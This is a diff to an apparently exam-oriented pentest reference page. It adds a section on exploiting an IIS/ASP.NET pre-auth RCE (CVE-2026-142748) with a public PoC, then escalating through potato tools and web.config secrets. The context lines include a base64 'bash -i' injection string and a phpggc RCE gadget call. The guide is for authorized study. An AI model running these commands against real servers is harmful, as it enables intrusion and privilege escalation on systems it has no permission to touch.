@@ -1066,6 +1066,39 @@ String cmd2="bash -c {echo,"+b64+"}|{base64,-d}|{bash,-i}"
 curl -s -o /dev/null -w "%{http_code}" http://$IP:7001/wls-wsat/CoordinatorPortType   # 200/500 = endpoint present (check version via console/headers); 404 = not this vector
 </code></pre>
 </details>
+<details id="ref-6-10-1-nemesiis-iis-aspnet-rce">
+<summary>6.10.1 NemesIIS — IIS / Classic ASP.NET Pre-Auth RCE (CVE-2026-142748)</summary>
+<div class="refFormatNotes"><p><b>When to use:</b> Only when the stack is proven IIS + classic ASP.NET (.NET Framework) — not from an open port 80 alone. Run the check first; 20-minute cap.</p><p><b>Expected output:</b> Check exit 0 = vulnerable; a <code>whoami</code> proof returns the <b>app pool identity</b> (for example <code>iis apppool\...</code>), not SYSTEM.</p><p><b>If it fails:</b> Patched (December 2026 .NET Framework update), modern path handling, or a C#-default site — note it and rotate to normal IIS enumeration (§6.10, §6.4 web.config/upload).</p></div>
+<p><code>[WEB:IIS] [WEB:ASPNET] [WEB:RCE] [CVE-2026-142748]</code></p>
+<p><strong>What it is:</strong> NemesIIS is a pre-authentication RCE in Microsoft IIS / ASP.NET Framework, <strong>CVE-2026-142748, CVSS 9.8</strong>, disclosed December 2026 and added to CISA KEV. One unauthenticated request reaches ASP.NET page compilation and executes a command as the <strong>app pool identity</strong>. Public PoC used by the owner for RCE on the Hutch practice box (31 Dec 2026): <a data-pre-exam-only href="https://github.com/Lulztigre/nemesiis-CVE-2026-142748" target="_blank" rel="noopener noreferrer">Lulztigre/nemesiis-CVE-2026-142748 ↗</a> (pre-exam only; checked 31 Dec 2026, HTTP 200). Disclosure write-up: <a data-pre-exam-only href="https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/" target="_blank" rel="noopener noreferrer">Unit 42 ↗</a>. Triage row: Appendix B CVE table.</p>
+<p><strong>Honest exam framing — triage rule still applies:</strong> this was <strong>patched by the 8 Dec 2026 .NET Framework update</strong>, so an exam box must predate that patch or be deliberately unpatched. Four questions before you spend time: could the box predate the CVE, is the exact vulnerable stack proven, are the preconditions in hand, can you explain the PoC in the report? Any "no" — note it and move on.</p>
+<h4>Preconditions — all of these, proven, not assumed</h4>
+<table class="ref-table"><thead><tr><th>Requirement</th><th>How you prove it</th><th>Stop / rotate when…</th></tr></thead><tbody>
+<tr><td>IIS 8–10 on Windows Server 2012–2025</td><td><code>Server: Microsoft-IIS/...</code> header, Windows service fingerprint</td><td>Apache/nginx, or IIS version outside range</td></tr>
+<tr><td>Classic ASP.NET on .NET Framework 4.x (3.5 also listed affected)</td><td><code>.aspx</code> pages, <code>X-AspNet-Version</code> / <code>X-Powered-By: ASP.NET</code>, ASP.NET error pages</td><td>ASP.NET Core / .NET 5+ only, static site, no .aspx surface</td></tr>
+<tr><td>Legacy path handling: <code>targetFramework</code> below 4.6.2, or <code>Switch.System.IO.UseLegacyPathHandling=true</code></td><td>Cannot be read remotely with certainty — the PoC <code>--check</code> is the test</td><td>Site targets 4.6.2+ without the switch: primitive not exposed</td></tr>
+<tr><td>Page compiled as VB.NET</td><td>Check result; a site with <code>defaultLanguage="C#"</code> blocks the VB injection</td><td>C#-default site (the C# variant needs non-default web.config settings — not a stock exploit)</td></tr>
+<tr><td>Unpatched: before the Dec 2026 .NET Framework update</td><td><code>--check</code> exit 0; locally, <code>System.Web.dll</code> below the fixed builds (4.8.9366.0 / 4.8.4813.0 / 4.7.4152.0 / 2.0.50727.9192)</td><td>Check says not confirmed — a remote check can prove vulnerable, never prove patched</td></tr>
+</tbody></table>
+<h4>Detection first, then one proof command</h4>
+<pre class="ref-code"><code class="language-bash"># STEP 0 — FINGERPRINT (prove the stack before any PoC)
+curl -sSI http://$IP/ | grep -Ei 'server:|x-aspnet|x-powered-by:'
+# Look for: Microsoft-IIS + ASP.NET + .aspx pages. Port 80 alone proves nothing.
+
+# STEP 1 — CHECK ONLY (no command sent). Exit 0 = vulnerable, 3 = not confirmed, 1 = inconclusive
+# PoC is pre-exam only — clone/read it before the exam, understand it, lab-test it:
+python3 PoC-NemesIIS.py --target http://$IP --check
+
+# STEP 2 — ONE PROOF COMMAND (only after exit 0; command travels in a header, output in the response)
+python3 PoC-NemesIIS.py --target http://$IP --command whoami
+# Expect the app pool identity, NOT SYSTEM. Screenshot: target + whoami + hostname/IP evidence.
+
+# STEP 3 — FROM APP POOL TO USEFUL ACCESS (normal Windows path, nothing exotic)
+# whoami /priv  -> SeImpersonatePrivilege? then §11.8 potato family (GodPotato first, SigmaPotato second)
+# Read web.config / connection strings, check for domain membership -> AD chapter if domain-joined
+# Prefer a proper shell (listener first, §6.9.3) over repeated one-shot commands.</code></pre>
+<p><strong>Validation and cleanup:</strong> prove execution with <code>whoami</code> plus <code>hostname</code> before claiming RCE; record the exact stack evidence, check exit code and identity for the report. The per-request form compiles a page per command and leaves IIS log entries — expected, note the time. Avoid the PoC's persistent-shell mode unless you need it: it stages a listener process on the target, so if you use it, stop it and remove anything you staged. A 403 usually means a WAF/proxy rewrote the URL shape, not that IIS is patched. Use only on authorized, in-scope targets and follow the current exam rules.</p>
+</details>
 <details id="ref-6-11-xxe-idor-xss-deserialization">
 <summary>6.11 XXE — XML External Entity</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> XML uploads or SOAP/XML endpoints appear; confirm external entities parse before OOB.</p></div>
@@ -1141,6 +1174,7 @@ phpggc Laravel/RCE1 system 'id'
 <tr><td><strong>PHP2Shell (2026) research / official PHP advisory</strong></td><td>For WordPress, Joomla, Drupal or PHP apps: check the actual PHP runtime plus session-upload/LFI/deserialization prerequisites. Fixed 21 Oct 2026 (8.2.35 / 8.3.36 / 8.4.27 / 8.5.12); chain still conditional — see §6.9.1.</td><td><a data-pre-exam-only href="https://github.com/ikow/php2shell-poc/tree/caffb96" target="_blank" rel="noopener noreferrer">Research PoC ↗</a> · <a data-pre-exam-only href="https://www.php.net/archive/2026.php" target="_blank" rel="noopener noreferrer">PHP vendor ↗</a></td></tr>
 <tr id="res-lfihunt"><td><strong>lfihunt</strong> (ksmtp, added 20 Dec 2026)</td><td>LFI / path-traversal finder and file reader for Linux and Windows targets. Self-described OSCP-safe (detection + reading only, no auto-shell) — author claim, not OffSec endorsement. New, small repo — read the code and lab-test first; see Best Tools.</td><td><a data-pre-exam-only href="https://github.com/ksmtp/lfihunt" target="_blank" rel="noopener noreferrer">lfihunt ↗</a></td></tr>
 <tr id="res-katana"><td><strong>katana</strong> (added 21 Dec 2026)</td><td>Web crawler for JavaScript-heavy apps: real routes/endpoints from pages and JS files when brute-forcing misses them. Low rate limit; AI/form-filling/secret-validation options stay off. See Best Tools.</td><td><a data-pre-exam-only href="https://github.com/projectdiscovery/katana" target="_blank" rel="noopener noreferrer">katana ↗</a></td></tr>
+<tr id="res-nemesiis"><td><strong>NemesIIS PoC — CVE-2026-142748</strong> (added 31 Dec 2026)</td><td>Pre-auth RCE check/PoC for IIS + classic ASP.NET (.NET Framework, legacy path handling). Patched 8 Dec 2026 — prove the stack first, <code>--check</code> before any command; see §6.10.1.</td><td><a data-pre-exam-only href="https://github.com/Lulztigre/nemesiis-CVE-2026-142748" target="_blank" rel="noopener noreferrer">NemesIIS PoC ↗</a></td></tr>
 </tbody></table>
 <p><strong>HackTricks</strong> (broad second reference) is general, not web-only — its single row lives in <a href="#res-hacktricks">Online Resources 20.3</a>.</p>
 <p><strong>Exam habit:</strong> identify the primitive first; use online references to validate it. Do not replace manual reasoning with prohibited automated exploitation.</p>
